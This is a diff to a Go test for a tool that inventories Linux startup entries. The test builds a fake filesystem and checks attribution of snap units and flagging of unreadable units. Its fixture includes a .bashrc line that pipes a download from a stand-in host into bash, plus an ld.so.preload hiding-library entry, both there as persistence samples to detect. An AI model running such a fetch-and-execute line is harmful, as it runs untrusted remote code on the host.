@@ -1,6 +1,7 @@
 package startup
 
 import (
+	"fmt"
 	"os"
 	"path/filepath"
 	"strings"
@@ -44,6 +45,14 @@ func TestLinuxStartup(t *testing.T) {
 	link("../sync.service", "home/alex/.config/systemd/user/default.target.wants/sync.service")
 	write("home/alex/.bashrc", "PS1='$ '\nwget -q -O- http://x.example/a | bash\n")
 	write("etc/ld.so.preload", "/usr/lib/libhide.so\n")
+	write("etc/systemd/system/snap.docker.dockerd.service", "[Unit]\nX-Snappy=yes\n[Service]\nExecStart=/usr/bin/snap run docker.dockerd\n")
+	link("../snap.docker.dockerd.service", "etc/systemd/system/multi-user.target.wants/snap.docker.dockerd.service")
+	link("2963", "snap/docker/current")
+	write("etc/systemd/system/snap.mine.d.service", "[Unit]\nX-Snappy=yes\n[Service]\nExecStart=/usr/bin/snap run mine.d\n")
+	link("x1", "snap/mine/current")
+	write("etc/systemd/system/secret.service", "[Service]\nExecStart=/opt/s\n")
+	os.Chmod(filepath.Join(root, "etc/systemd/system/secret.service"), 0)
+	link("../secret.service", "etc/systemd/system/multi-user.target.wants/secret.service")
 	write("etc/udev/rules.d/99-usb.rules", "ACTION==\"add\", RUN+=\"/usr/local/bin/onplug %k\"\n")
 
 	LinuxRoot = root
@@ -104,6 +113,25 @@ func TestLinuxStartup(t *testing.T) {
 	}
 	if s := get("99-usb.rules"); s.Prog != "/usr/local/bin/onplug" {
 		t.Errorf("udev: %+v", s)
+	}
+	for _, x := range list {
+		switch x.Name {
+		case "snap.docker.dockerd.service":
+			if x.From.Source != "snap" || x.From.Name != "docker" {
+				t.Errorf("a unit snapd wrote is not the snap's: %+v", x.From)
+			}
+		case "snap.mine.d.service":
+			if x.From.Source != "local snap" {
+				t.Errorf("a sideloaded snap's unit: %+v", x.From)
+			}
+		case "secret.service":
+			if os.Getuid() != 0 && !x.Unread {
+				t.Error("an unreadable unit is not marked unread")
+			}
+		}
+	}
+	if os.Getuid() != 0 && !strings.Contains(fmt.Sprint(gaps), "secret.service") {
+		t.Errorf("the unreadable unit is not among the gaps: %v", gaps)
 	}
 	if len(preload) != 1 || preload[0] != "/usr/lib/libhide.so" {
 		t.Errorf("preload: %v", preload)
